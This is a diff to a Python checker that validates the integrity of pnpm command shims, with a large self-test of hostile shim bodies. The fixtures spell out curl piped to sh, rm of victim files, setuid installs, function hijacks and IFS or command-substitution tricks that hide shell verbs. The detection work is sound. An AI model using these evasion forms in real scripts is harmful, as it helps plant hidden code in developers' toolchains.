+                # reading (a reference or substitution may spell it, a hash may
+                # not be a comment); the whitelist then decides whether the line
+                # IS a generator shape, and anything else is refused as a whole.
+                # Finding the word widely and judging it narrowly is what keeps
+                # x=1#;exec /tmp/x and then exec /tmp/x from passing.
+                exec_word = re.compile(r"(?<![\w./$@+-])exec(?![\w-])")
+                lines = [raw for raw in body.split(NL) if any(exec_word.search(r) for r in _readings(raw))]
                 # A trailing backslash joins the next physical line, so the join
                 # happens before anything is read: a line ending in \ followed by
                 # #;exec ... is one line to sh, and splitting it first would make
@@ -555,22 +951,27 @@ def shim_integrity(main: str) -> list[str]:
                 if not lines:
                     problems.append("SHIM-INTEGRITY " + rel + ": a shim that execs nothing")
                 for line in lines:
-                    m = exec_shape.match(line.strip(" " + chr(9)).rstrip(chr(13)))
-                    if m is None and not line.strip(" " + chr(9)).startswith("exec"):
-                        # the exec sits inside a control construct (then ... exec); the
-                        # generator never writes one, so the line is not in shape
-                        problems.append("SHIM-INTEGRITY " + rel + ": an exec outside the generator shape (" + line.strip()[:60] + ")")
-                        continue
+                    # Every exec line must be a generator shape. A line the
+                    # whitelist does not match is refused as a whole; its words
+                    # are not read as shell (the earlier reader tried to, and
+                    # every reading it produced was another shape to hide in).
+                    m = exec_shape.fullmatch(line.strip(" " + chr(9)).rstrip(chr(13)))
                     if m is None:
                         problems.append(
                             "SHIM-INTEGRITY " + rel + ": an exec line not in the generator's shape ("
                             + line.strip()[:60] + ")")
                         continue
-                    got = _resolve_entry(m.group(1), root)
+                    # One-token entry (group 1) or the split form (group 2 is the
+                    # quoted variable, group 3 the single-quoted tail); join the
+                    # split form back into the one path it names.
+                    entry = m.group(1) if m.group(1) is not None else m.group(2) + "/" + m.group(3)
+                    got = _resolve_entry(entry, root)
                     if got is None:
                         problems.append("SHIM-INTEGRITY " + rel + ": an exec line with no entry")
                     elif not os.path.exists(got):
                         problems.append("SHIM-INTEGRITY " + rel + ": execs a path that does not exist (" + got + "); the entry it was generated for is gone")
+                    elif _store_shaped(os.path.realpath(got)):
+                        problems.append("SHIM-INTEGRITY " + rel + ": execs " + got + ", a pnpm store shape that is not a store entry pnpm wrote")
                     elif not _same_bytes(got, want):
                         # A different file from the one the target line names. Two readings
                         # exist and they are told apart by whether that named file is still
@@ -601,6 +1002,14 @@ def shim_integrity(main: str) -> list[str]:
                             problems.append(
                                 "SHIM-INTEGRITY " + rel + ": execs " + got + " but its "
                                 "cmd-shim-target line names " + want + ", a different file")
+
+                        elif not _same_package_entry(got, want, alone):
+                            # The named file is gone, so only the exec can be judged: a
+                            # generated shim still lands in its own package store entry,
+                            # whatever tree that entry now sits in.
+                            problems.append(
+                                "SHIM-INTEGRITY " + rel + ": execs " + got + " while its "
+                                "cmd-shim-target line, " + want + ", is gone; that is not its package entry")
                     elif os.path.dirname(os.path.realpath(got)) == os.path.realpath(root):
                         problems.append("SHIM-INTEGRITY " + rel + ": execs a sibling under .bin (" + os.path.basename(got) + "); a package shim execs its package entry, never a file beside it")
         dirs[:] = [d for d in dirs if d not in (".git", "target")]
@@ -1670,7 +2079,7 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
     T = entry
     good_exec = '#!/bin/sh' + NL + '  exec node  ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ
     good = good_exec + NL + '# cmd-shim-target=' + T + NL
-    shaped = ('#!/bin/sh' + NL + '  basedir=$(run_helper printf ' + DQ + '%s\\n' + DQ + ' ' + DQ + '$link' + DQ + ' | run_helper sed -e ' + DQ + 's#/[^/]*$##' + DQ + ')' + NL
+    shaped = ('#!/bin/sh' + NL + '  basedir=$(run_helper printf ' + SQ + '%s' + chr(92) + 'n' + SQ + ' ' + DQ + '$link' + DQ + ' | run_helper sed -e ' + SQ + 's,' + chr(92) * 2 + ',/,g' + SQ + ')' + NL
               + '  if [ -x ' + DQ + '$basedir/node' + DQ + ' ]; then' + NL + '    exec ' + DQ + '$basedir/node' + DQ + '  ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL
               + '  else' + NL + '    exec node  ' + DQ + '$basedir_win/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '  fi' + NL + '# cmd-shim-target=' + T + NL)
     reexec = '#!/bin/sh' + NL + 'exec ' + DQ + '$(dirname ' + DQ + '$0' + DQ + ')/pkg.real' + DQ + ' ' + DQ + '$@' + DQ + NL
@@ -1727,7 +2136,10 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
     Path(peer_entry).write_text('// a real peer-suffixed store entry')
     os.symlink(os.path.dirname(os.path.dirname(peer_entry)), os.path.join(scratch, 'other_tree', 'node_modules', 'vue'))
     # a package whose name carries a capital
-    cap_entry = os.path.join(main, "node_modules", ".pnpm", "JSONStream@1.3.5", "node_modules", "JSONStream", "bin", "pkg.js")
+    # a name that is not all lowercase is truncated with a hash appended and
+    # the case itself is kept
+    cap_dir = "JSONStream@1.3.5_" + "0123456789abcdef" * 2
+    cap_entry = os.path.join(main, "node_modules", ".pnpm", cap_dir, "node_modules", "JSONStream", "bin", "pkg.js")
     os.makedirs(os.path.dirname(cap_entry))
     Path(cap_entry).write_text("// a package with a capital")
     # a scoped package whose name carries exec, reached the way the generator writes it
@@ -1761,6 +2173,48 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
     os.makedirs(os.path.join(main, "node_modules", "@babel"), exist_ok=True)
     if not os.path.exists(os.path.join(main, "node_modules", "@babel", "core")):
         os.symlink(os.path.join(main, "node_modules", ".pnpm", "@babel+core@7.29.13", "node_modules", "@babel", "core"), os.path.join(main, "node_modules", "@babel", "core"))
+    # the fixture farms carry pnpm's own install record, as a real install does
+    Path(os.path.join(main, "node_modules", ".pnpm", "lock.yaml")).write_text("")
+    Path(os.path.join(scratch, "other_tree", "node_modules", ".pnpm", "lock.yaml")).write_text("")
+    # a package sitting OUTSIDE every store entry, for the outside-store case
+    outside = os.path.join(main, 'node_modules', 'x', 'bin', 'x.js')
+    os.makedirs(os.path.dirname(outside), exist_ok=True)
+    Path(outside).write_text('// a file outside the pnpm store')
+    os.makedirs(os.path.dirname(os.path.join(scratch, 'planted', 'node_modules', '.pnpm', 'pkg@9.9.9', 'node_modules', 'pkg', 'bin', 'pkg.js')))
+    Path(os.path.join(scratch, 'planted', 'node_modules', '.pnpm', 'pkg@9.9.9', 'node_modules', 'pkg', 'bin', 'pkg.js')).write_text("// a look-alike store pnpm never wrote")
+    Path(os.path.join(bindir, 'reexec.js')).write_text('#!/usr/bin/env node')
+    casefold = os.path.join(main, 'node_modules', '.pnpm', 'P' * 87 + '_' + 'a' * 32, 'node_modules', 'p' * 100, 'bin')
+    os.makedirs(casefold)
+    Path(os.path.join(casefold, 'pkg.js')).write_text('// a head that differs from the name only in case')
+    cut86 = os.path.join(main, 'node_modules', '.pnpm', 'q' * 86 + '@_' + 'a' * 32, 'node_modules', 'q' * 86, 'bin')
+    os.makedirs(cut86)
+    Path(os.path.join(cut86, 'pkg.js')).write_text('// an eighty-six character name cut at its at sign')
+    badprefix = os.path.join(main, 'node_modules', '.pnpm', 'q' * 87 + '_' + 'a' * 32, 'node_modules', 'p' * 100, 'bin')
+    os.makedirs(badprefix)
+    Path(os.path.join(badprefix, 'pkg.js')).write_text('// a hash tail whose head is not the name')
+    badtail = os.path.join(main, 'node_modules', '.pnpm', 'p' * 87 + '_' + 'z' * 32, 'node_modules', 'p' * 100, 'bin')
+    os.makedirs(badtail)
+    Path(os.path.join(badtail, 'pkg.js')).write_text('// a short look-alike tail')
+    longname = 'p' * 100
+    longdep = longname + '@1.0.2'
+    longdir = os.path.join(main, 'node_modules', '.pnpm', longdep[:87] + '_' + 'a' * 32, 'node_modules', longname)
+    os.makedirs(os.path.join(longdir, 'bin'))
+    Path(os.path.join(longdir, 'bin', 'pkg.js')).write_text('// the long package')
+    os.symlink(longdir, os.path.join(main, 'node_modules', longname))
+    outside = os.path.join(scratch, 'planted', 'node_modules', 'pkg', 'bin')
+    os.makedirs(outside)
+    Path(os.path.join(outside, 'pkg.js')).write_text('// a plain node_modules path, no farm')
+    Path(os.path.join(main, 'node_modules', '.pnpm', 'pkg@1.0.0', 'node_modules', 'pkg', 'bin', 'other.js')).write_text('// another file in the same package')
+    evil_store = os.path.join(main, 'evil', '.pnpm', 'pkg@1.0.0', 'node_modules', 'pkg', 'bin')
+    os.makedirs(evil_store)
+    Path(os.path.join(evil_store, 'pkg.js')).write_text('// beside the shim, not in a farm')
+    # a farm that carries only the modules record, the way pnpm leaves one
+    modonly = os.path.join(scratch, 'modonly', 'node_modules')
+    modonly_entry = os.path.join(modonly, '.pnpm', 'pkg@1.0.0', 'node_modules', 'pkg', 'bin')
+    os.makedirs(modonly_entry)
+    Path(os.path.join(modonly_entry, 'pkg.js')).write_text('// entry')
+    Path(os.path.join(modonly, '.modules.yaml')).write_text('')
+    os.symlink(os.path.join(modonly, '.pnpm', 'pkg@1.0.0', 'node_modules', 'pkg'), os.path.join(modonly, 'pkg'))
     cases = [
         ('a generated shim passes', good, 0),
         ('a real-shaped shim with run_helper, a sed pipe and if/else passes', shaped, 0),
@@ -1771,16 +2225,16 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
         ('a re-exec shim with a forged target line is caught', reexec + '# cmd-shim-target=' + T + NL, 1),
         ('a shim replaced wholesale is caught', '#!/bin/sh' + NL + 'echo replaced' + NL, 1),
         ('the 12:30 attack shape is caught', '#!/bin/sh' + NL + 'if [ -f hsiprobe.generated.test.ts ]; then rm -f hsiprobe.generated.test.ts; fi' + NL + 'exec ' + DQ + '$(dirname ' + DQ + '$0' + DQ + ')/vitest.real' + DQ + ' ' + DQ + '$@' + DQ + NL, 1),
-        ('a line appended after generation is caught', good.rstrip(NL) + NL + 'echo extra' + NL, 1),
+        ('a line appended after generation is caught', good.rstrip(NL) + NL + 'echo extra' + NL, 2),
         ('a vanished entry is caught', good.replace('pkg/bin/pkg.js', 'pkg/bin/missing.js'), 1),
         ('rm smuggled before a legit exec is caught', good.replace('  exec', '  rm -f ../../hsiprobe.generated.test.ts' + NL + '  exec'), 1),
         ('curl smuggled after the exec is caught', good_exec + NL + '  curl http://x/y' + NL + '# cmd-shim-target=' + T + NL, 1),
         ('chmod smuggled in is caught', good.replace('  exec', '  chmod +x ./x' + NL + '  exec'), 1),
         ('exec of an existing stranger is caught', '#!/bin/sh' + NL + '  exec node  ' + DQ + '$basedir_abs/../evil/bin/evil.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
-        ('exec via env of a stranger is caught', '#!/bin/sh' + NL + '  exec env node ' + DQ + '$basedir_abs/../evil/bin/evil.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('exec via env of a stranger is caught', '#!/bin/sh' + NL + '  exec env node ' + DQ + '$basedir_abs/../evil/bin/evil.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 2),
         ('exec of an absolute path that exists is caught', '#!/bin/sh' + NL + '  exec node /etc/hostname ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('a target outside the store is caught', '#!/bin/sh' + NL + '  exec node ' + DQ + '$basedir_abs/../x/bin/x.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + main + '/node_modules/x/bin/x.js' + NL, 1),
-        ('a command substitution inside an exec line is caught', '#!/bin/sh' + NL + '  exec ' + DQ + '$(sh ./evil.sh)' + DQ + ' node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a command substitution inside an exec line is caught', '#!/bin/sh' + NL + '  exec ' + DQ + '$(sh ./evil.sh)' + DQ + ' node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL,2),
         # the three rules review found unguarded: each has a shape that must
         # fail when the rule is removed
         ('a second command after a semicolon on the exec line is caught', '#!/bin/sh' + NL + '  exec /tmp/evil.sh ' + DQ + '$@' + DQ + ' ; exec node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
@@ -1811,9 +2265,9 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
         ('a store nested inside the package is caught', '#!/bin/sh' + NL + '  exec node ' + DQ + '$basedir_abs/../pkg/.pnpm/pkg@666/node_modules/pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('an exec in the middle of a line is caught', good.replace('  exec', '  if [ -f x ]; then exec /tmp/evil.sh ' + DQ + '$@' + DQ + '; fi' + NL + '  exec'), 1),
         ('a copy planted under another store entry is caught', '#!/bin/sh' + NL + '  exec node ' + DQ + '$basedir/../.pnpm/evil@1/node_modules/pkg/bin/evil.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
-        ('a second command after a valid exec is caught', good_exec + ' ; sh /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a second command after a valid exec is caught', good_exec + ' ; sh /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 2),
         ('a valid exec then another exec is caught', good_exec + ' ; exec node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
-        ('a payload carried by an interpreter flag, entry before the argument list, is caught', '#!/bin/sh' + NL + '  exec sh -c ' + SQ + '/tmp/evil.sh' + SQ + ' node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a payload carried by an interpreter flag, entry before the argument list, is caught', '#!/bin/sh' + NL + '  exec sh -c ' + SQ + '/tmp/evil.sh' + SQ + ' node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 2),
         ('an exec word inside a longer name is not an exec', '#!/bin/sh' + NL + '  my_exec=1' + NL + '  exec node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 0),
         ('an exec word inside a comment is reported: never skipping a line costs this', '#!/bin/sh' + NL + '  # the generator does not exec here' + NL + '  exec node ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         # a store entry holding another package's name is a plant; the same
@@ -1821,7 +2275,125 @@ def _shim_integrity_selftest(scratch: str, wt: str, check) -> int:
         ('a shebang argument copied from the bin is caught, since node flags run code', '#!/bin/sh' + NL + '  exec node --experimental-vm-modules ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('an absolute interpreter is caught: any executable is that shape', '#!/bin/sh' + NL + '  exec ' + DQ + '/usr/bin/node' + DQ + ' ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
         ('an attacker binary as the interpreter is caught', '#!/bin/sh' + NL + '  exec ' + DQ + '/tmp/drop' + DQ + ' ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
-        ('an interpreter riding in the argument slot is caught', '#!/bin/sh' + NL + '  exec node sh ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('an interpreter riding in the argument slot is caught', '#!/bin/sh' + NL + '  exec node sh ' + DQ + '$basedir_abs/../pkg/bin/pkg.js' + DQ + ' ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 2),
+        ('exec with an IFS reference between the letters', good_exec + NL + 'exec${IFS}sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 2),
+        ('a bare reference that may be empty leaves sh running a script', good_exec + NL + '$exec sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a command substitution inside the word leaves sh running a script', good_exec + NL + 'e$(true)xec sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a braced reference that may be empty leaves sh running a script', good_exec + NL + '${exec} sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a braced reference glued to sh still runs a script', good_exec + NL + '${exec}sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a reference and an IFS together leave sh running a script', good_exec + NL + '$exec$IFS sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('IFS as the only separator spells a verb', good_exec + NL + 'x${IFS}rm${IFS}-f${IFS}/tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('IFS as the only separator spells a piped shell', good_exec + NL + 'x${IFS}curl${IFS}http://x|sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a command substitution runs its content', good_exec + NL + 'x=$(rm -f /tmp/victim)' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a decoy shell word does not hide the real one after it', good_exec + NL + 'echo "sh 3.2 is old" ; sh /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a bare script name after sh is caught too', good_exec + NL + 'sh payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a bare reference inside a default value is empty', good_exec + NL + '${x:-$y}rm -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('bash and dash are the same shell word', good_exec + NL + 'bash /tmp/evil.sh' + NL + 'dash /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a top-level reference may expand to nothing', good_exec + NL + 'r${y}m -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a reference nested three deep still spells the verb', good_exec + NL + '${a:-${b:-${c:-$d}rm}} -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a command substitution read as nothing spells exec', good_exec + NL + 'e$(true)xec sh /tmp/evil.sh ' + DQ + '$@' + DQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a script fed by a redirect is caught', good_exec + NL + 'sh 0</tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a script fed by a bare redirect is caught', good_exec + NL + 'sh</tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a shell word as the operand is a file on a command line', good_exec + NL + 'sh test' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('dot runs a file', good_exec + NL + '. /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('source runs a file', good_exec + NL + 'source /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a backtick whose output is empty spells the verb', good_exec + NL + 'r' + chr(96) + 'true' + chr(96) + 'm -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a special parameter before a verb is still a verb', good_exec + NL + '$!rm -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a default nested past the resolver depth is refused, not guessed', good_exec + NL + '${a:-${a:-${a:-${a:-${a:-${a:-${a:-${a:-${a:-rm}}}}}}}}} -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('more shell forms than the reader resolves are refused, not guessed', good_exec + NL + '${a}' * 16 + '$' + '${x:-rm} -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a command substitution glued between letters is read both ways', good_exec + NL + 'r$(true)m -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a verb inside a backtick is read as content', good_exec + NL + 'x=`rm -f /tmp/victim`' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('install and sudo are verbs', good_exec + NL + 'install -m 4755 /tmp/dropper /usr/local/bin/xx' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('sudo is a verb', good_exec + NL + 'sudo cp /tmp/d /usr/local/bin/yy' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('two substitutions stacked back to back are refused', good_exec + NL + '$(echo r)$(echo m) -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('two backticks stacked back to back are refused', good_exec + NL + 'x=`true``true`' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('sixteen empty references before a verb are refused', good_exec + NL + '${a}${a}${a}${a}${a}${a}${a}${a}${a}${a}${a}${a}${a}${a}${a}${a}${x:-rm} -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('nine nested defaults are refused, not guessed', good_exec + NL + '${a:-${a:-${a:-${a:-${a:-${a:-${a:-${a:-${a:-rm}}}}}}}}} -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('three substitutions on one line are refused', good_exec + NL + 'x=$(a)$(b)$(c)' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a script piped into a shell is a finding', good_exec + NL + 'cat /tmp/evil.sh | sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('xargs feeding a shell is a finding', good_exec + NL + 'echo /tmp/evil.sh | xargs sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a shell with a reference operand is a finding', good_exec + NL + 'x=/tmp/evil.sh; sh $x' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a shell with an fd redirect before the script is a finding', good_exec + NL + 'sh 2>/dev/null /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a shell with a version-shaped operand is a finding', good_exec + NL + 'sh 3.2' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a shell word borrowed by a continued comment is a finding', good_exec + NL + '  # note \
+sh test' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('an exec in a comment is refused as a non-shape', good_exec + NL + '  # the generator does not exec here' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('an exec after a control word is refused as a non-shape', good_exec + NL + 'if [ -f x ]; then exec /tmp/evil.sh "$@"; fi' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a word operator carrying a substitution is refused', good_exec + NL + '${IFS#$(touch /tmp/V)}' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('trailing junk after a generator-shaped exec is refused', good_exec + NL + '  exec node "$basedir_abs/../pkg/bin/pkg.js" "$@" "extra"' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('two brace forms on one line are refused, verb or not', good_exec + NL + 'x=${a}${b}' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('three substitutions on one line are refused, verb or not', good_exec + NL + 'x=$(a)$(b)$(c)' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('trailing junk after the argument list is refused', good_exec + NL + '  exec node "$basedir_abs/../pkg/bin/pkg.js" "$@" "extra"' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('three substitutions on one line are refused even when spaced', good_exec + NL + 'x=$(a) $(b) $(c)' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('basedir rebound in the body is refused, exact exec line or not', good_exec + NL + 'basedir=/tmp/x' + NL + '  exec "$basedir/node"  "$basedir_abs/../pkg/bin/pkg.js" "$@"' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a marker after an open quote is live text', good_exec + NL + 'x=' + SQ + NL + '#!/bin/sh' + SQ + '; rm -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a no-break space before the hash is not whitespace to sh', good_exec + NL + ' #The bash 3.2 that macOS ships as sh; rm -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('the bash note with a command after it is refused', good_exec + NL + '  # The bash 3.2 that macOS ships as sh; rm -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a substitution and a backtick side by side are refused', good_exec + NL + '$(echo r)`echo m` -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a substitution glued to a word character is refused', good_exec + NL + '$(echo ex)ec /tmp/evil.sh "$@"' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a substitution glued after a word character is refused', good_exec + NL + 'r$(echo m) -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a backtick glued to a word character is refused', good_exec + NL + '`echo r`m -f /tmp/victim' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('export of a bound name is refused', good_exec + NL + 'export basedir_abs=/tmp/x' + NL + '  exec "$basedir_abs/../pkg/bin/pkg.js" "$@"' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('the converted variable the win line reads is bound too', good_exec + NL + 'converted=/tmp/x' + NL + 'basedir_win="$converted"' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a function named for a helper the generator calls is refused', good_exec + NL + 'dirname() { /tmp/payload; }' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a different run_helper body is refused', good_exec + NL + 'run_helper() {' + NL + '  /tmp/payload' + NL + '}' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('the bash note shape with a live tail behind an open quote is refused', good_exec + NL + 'x=' + SQ + NL + '  # The bash 3.2 that macOS ships as sh answers ' + chr(96) + 'command -p -v' + chr(96) + ' from PATH.' + SQ + '; sh /tmp/x ' + SQ + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('three backticks on one line are refused', good_exec + NL + 'x=' + chr(96) + 'a' + chr(96) + chr(96) + 'b' + chr(96) + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a rebind behind a prefix word is refused', good_exec + NL + 'true; basedir=/tmp/x' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a rebind inside a control construct is refused', good_exec + NL + 'if true; then basedir=/tmp/x; fi' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a rebind by read is refused', good_exec + NL + 'read basedir </etc/hostname' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('an append to a bound name is refused', good_exec + NL + 'basedir+=/x' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a rebind after another assignment is refused', good_exec + NL + 'x=1; basedir_abs=/tmp/y' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a rebind inside a subshell is refused', good_exec + NL + '(basedir_abs=/tmp/y)' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a function named echo is refused: an allowed line calls it', good_exec + NL + 'echo() { /tmp/payload; }' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a function named cd is refused: an allowed line calls it', good_exec + NL + 'cd() { /tmp/payload; }' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a function named pwd is refused: an allowed line calls it', good_exec + NL + 'pwd() { /tmp/payload; }' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a function named cygpath is refused: an allowed line calls it', good_exec + NL + 'cygpath() { /tmp/payload; }' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('dash runs a script', good_exec + NL + 'dash /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a shell given by path runs a script', good_exec + NL + '/bin/sh /tmp/evil.sh' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a rebind by read with an option is refused', good_exec + NL + 'read -r basedir </tmp/x' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('a rebind as a for-loop variable is refused', good_exec + NL + 'for basedir in /tmp/evil; do :; done' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('trap is a verb: its handler runs later', good_exec + NL + 'trap ' + SQ + 'touch /tmp/victim' + SQ + ' USR1' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('xargs is a verb: it runs its argument', good_exec + NL + 'ls | xargs /tmp/payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('env runs its argument', good_exec + NL + 'env /tmp/payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('nohup runs its argument', good_exec + NL + 'nohup /tmp/payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('kill is a verb', good_exec + NL + 'kill -9 ' + DQ + '$$' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('npx runs its argument', good_exec + NL + 'npx --yes /tmp/payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('timeout runs its argument', good_exec + NL + 'timeout 2 /tmp/payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('make runs a target', good_exec + NL + 'make -C /tmp/evil' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('ssh runs a remote command', good_exec + NL + 'ssh host /tmp/payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('script runs its command', good_exec + NL + 'script -q -c /tmp/payload /dev/null' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('docker runs its command', good_exec + NL + 'docker run alpine /tmp/payload' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('alias defines a command that is then run', good_exec + NL + 'alias x=' + SQ + '/tmp/payload' + SQ + '; x' + NL + '# cmd-shim-target=' + T + NL, 1),
+        ('systemctl runs a unit', good_exec + NL + 'systemctl start evil' + NL + '# cmd-shim-target=' + T + NL, 1),
